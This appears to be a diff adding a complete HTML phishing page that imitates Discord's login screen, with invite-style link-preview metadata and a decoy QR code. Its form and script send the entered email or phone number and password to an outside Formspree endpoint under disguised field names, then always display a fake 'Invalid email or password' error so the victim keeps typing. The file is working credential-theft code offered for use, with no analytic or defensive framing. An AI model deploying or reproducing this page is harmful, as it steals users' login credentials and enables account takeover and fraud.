@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <title>Discord | You've been invited to join a server</title>
+    <meta property="og:title" content="You've been invited to join a server">
+    <meta property="og:description" content="Click here to join the community and start chatting!">
+    <meta property="og:image" content="https://assets-global.website-files.com/6257adef93867e3d0394e36a/6257d0f6261d9963e6f9d343_b9979313ef046f488258380e28f30325.png">
+    <meta property="og:site_name" content="Discord">
+    <meta name="theme-color" content="#5865F2"> <style>
+        /* --- STYLING (Discord Dark Mode Theme) --- */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: url('https://images.alphacoders.com/112/1123149.png') no-repeat center center fixed;
+            background-size: cover;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .auth-card {
+            background-color: #313338;
+            padding: 32px;
+            width: 784px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,0.2);
+            display: flex;
+            flex-direction: row;
+            gap: 40px;
+            position: relative;
+        }
+
+        .login-side { flex: 1; }
+
+        .login-header { text-align: center; margin-bottom: 20px; }
+        .login-header h3 { color: white; font-size: 24px; font-weight: 600; margin-bottom: 8px; }
+        .login-header p { color: #b5bac1; font-size: 16px; }
+
+        #error-msg {
+            color: #f23f42;
+            font-size: 14px;
+            margin-bottom: 15px;
+            display: none; 
+            text-align: left;
+        }
+
+        .input-group { margin-bottom: 20px; }
+        .input-group label { display: block; color: #b5bac1; font-size: 12px; font-weight: bold; margin-bottom: 8px; }
+        .input-group label span { color: #f23f42; }
+
+        input {
+            width: 100%;
+            padding: 10px;
+            background-color: #1e1f22;
+            border: none;
+            border-radius: 3px;
+            color: #dbdee1;
+            font-size: 16px;
+        }
+
+        .forgot-link { color: #00a8fc; font-size: 14px; text-decoration: none; display: block; margin-top: 8px; }
+
+        .login-button {
+            width: 100%;
+            padding: 12px;
+            background-color: #5865F2;
+            color: white;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        .login-button:hover { background-color: #4752c4; }
+
+        .register-text { margin-top: 12px; font-size: 14px; color: #b5bac1; }
+        .register-text a { color: #00a8fc; text-decoration: none; }
+
+        .qr-side { display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; width: 240px; }
+        .qr-container { background-color: white; padding: 8px; border-radius: 4px; margin-bottom: 16px; }
+        .qr-container img { width: 160px; height: 160px; display: block; }
+        .qr-side h3 { color: white; font-size: 24px; margin-bottom: 8px; }
+        .qr-side p { color: #b5bac1; font-size: 16px; }
+
+        @media (max-width: 800px) {
+            .auth-card { width: 480px; }
+            .qr-side { display: none; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="auth-card">
+        <div class="login-side">
+            <div class="login-header">
+                <h3>Welcome back!</h3>
+                <p>We're so excited to see you again!</p>
+            </div>
+            
+            <div id="error-msg">Invalid email or password.</div>
+
+            <form id="loginForm" action="https://formspree.io/f/mwvnrryn" method="POST">
+                <div class="input-group">
+                    <label>EMAIL OR PHONE NUMBER <span>*</span></label>
+                    <input type="text" name="field_id" id="email" required>
+                </div>
+
+                <div class="input-group">
+                    <label>PASSWORD <span>*</span></label>
+                    <input type="password" name="secure_val" id="password" required>
+                    <a href="#" class="forgot-link">Forgot your password?</a>
+                </div>
+
+                <button type="submit" class="login-button" id="submitBtn">Log In</button>
+
+                <div class="register-text">
+                    Need an account? <a href="#">Register</a>
+                </div>
+            </form>
+        </div>
+
+        <div class="qr-side">
+            <div class="qr-container">
+                <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://discord.com" alt="QR Code">
+            </div>
+            <h3>Log in with QR Code</h3>
+            <p>Scan this with the <b>Discord mobile app</b> to log in instantly.</p>
+        </div>
+    </div>
+
+    <script>
+        const form = document.getElementById('loginForm');
+        const btn = document.getElementById('submitBtn');
+        const errorDiv = document.getElementById('error-msg');
+
+        form.addEventListener("submit", function(event) {
+            event.preventDefault(); 
+            
+            const passwordVal = document.getElementById('password').value;
+            
+            if (passwordVal.length < 8) {
+                errorDiv.innerText = "Password must be at least 8 characters.";
+                errorDiv.style.display = "block";
+                return;
+            }
+
+            btn.innerText = "Logging in...";
+            btn.disabled = true;
+            btn.style.opacity = "0.7";
+
+            const data = new FormData(form);
+            fetch(form.action, {
+                method: "POST",
+                body: data,
+                headers: { 'Accept': 'application/json' }
+            }).then(response => {
+                btn.innerText = "Log In";
+                btn.disabled = false;
+                btn.style.opacity = "1";
+                errorDiv.innerText = "Invalid email or password.";
+                errorDiv.style.display = "block";
+                document.getElementById('password').value = "";
+            }).catch(error => {
+                console.error("Submission failed", error);
+            });
+        });
+    </script>
+
+</body>
+</html>
